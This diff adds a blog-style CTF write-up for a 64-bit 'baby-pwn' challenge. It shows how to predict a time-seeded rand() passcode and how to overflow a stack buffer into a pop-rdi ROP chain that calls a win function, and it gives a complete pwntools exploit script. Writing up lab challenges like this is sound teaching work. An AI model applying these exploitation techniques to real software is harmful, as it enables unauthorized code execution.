@@ -1,0 +1,101 @@
+---
+title: 'baby-pwn - rand() Prediction + ret2win'
+date: '2025-10-20'
+tags: ['pwn', 'binary exploitation', 'ctf', 'ROP', 'ret2win', '64-bit']
+draft: false
+images: []
+summary: 'a 64 bit challenge in two acts , first predict a time() seeded rand() to get past the gate , then overflow into a short ROP chain that sets rdi and calls the win function'
+authors: ['default']
+---
+
+## Solution
+
+this one from the arena set is really two mini challenges stacked on top of each other . first it asks
+for a passcode that has to equal a rand() value , and then once you are past the gate theres the
+actual overflow . lets take them one at a time .
+
+### act 1 , guess the random passcode
+
+```c
+srand(time(NULL));
+int to_guess = rand();
+int guess_me = -1;
+scanf("%d", &guess_me);
+if(to_guess == guess_me){ /* proceed to identify() */ }
+```
+
+it seeds the rng with time(NULL) . and heres the thing , time(NULL) is just the current second , which
+i obviously also know . so this isnt random at all . i replay the exact same srand and rand sequence
+on my side using libc's own functions , and whatever it spits out is the passcode
+
+```python
+current_time = int(time.time())
+libc = ctypes.CDLL("libc.so.6")
+libc.srand(current_time)
+predicted_passcode = libc.rand()
+```
+
+as long as i send it in the same second the program ran , our clocks agree and the guess is spot on .
+
+### act 2 , the overflow and the win function
+
+once youre in , identify has the real bug , a buffer thats read way past its size :
+
+```c
+void identify(int pass) {
+    char name[BUFFER_SIZE/2];              // 0x80 bytes
+    fgets(name, BUFFER_SIZE * 2, stdin);   // reads 0x200 bytes -> big overflow
+}
+```
+
+and the target :
+
+```c
+void get_flag(int __v1) {
+    if(__v1 == 0xdeadbeef) { /* open and print /flag */ }
+}
+```
+
+so get_flag only coughs up the flag if its argument is 0xdeadbeef . this is x86-64 , and the first
+argument goes in rdi , so i cant just jump to get_flag , i need to set rdi first . thats a one gadget
+job , pop rdi then ret . the offset to the saved return address works out to 136 bytes (0x80 buffer +
+8 for the saved rbp)
+
+```python
+from pwn import *
+import time, ctypes
+
+context.binary = elf = ELF("./baby-pwn_bb5b96bb")
+
+rop = ROP(elf)
+pop_rdi = rop.find_gadget(['pop rdi', 'ret']).address
+
+io = process("./baby-pwn_bb5b96bb")
+
+# act 1 : predict the passcode
+current_time = int(time.time())
+libc = ctypes.CDLL("libc.so.6")
+libc.srand(current_time)
+predicted_passcode = libc.rand()
+
+io.recvuntil(b"> ")
+io.sendline(str(predicted_passcode).encode())
+io.recvuntil(b"u?\n")
+
+# act 2 : overflow -> pop rdi -> 0xdeadbeef -> get_flag
+payload  = b"A" * 136
+payload += p64(pop_rdi)
+payload += p64(0xdeadbeef)
+payload += p64(elf.sym['get_flag'])
+
+io.sendline(payload)
+io.interactive()
+```
+
+so , predict the rng to walk past the gate , then a tiny three link ROP chain loads rdi with
+0xdeadbeef and jumps into get_flag , which prints /flag . two tricks , one shell worth of satisfaction
+.
+
+---
+
+**Challenge files and exploit** are up on my pwn repo here → [pwn / arena/baby-pwn](https://github.com/HammadAhmedCheema/pwn/tree/main/arena/baby-pwn)
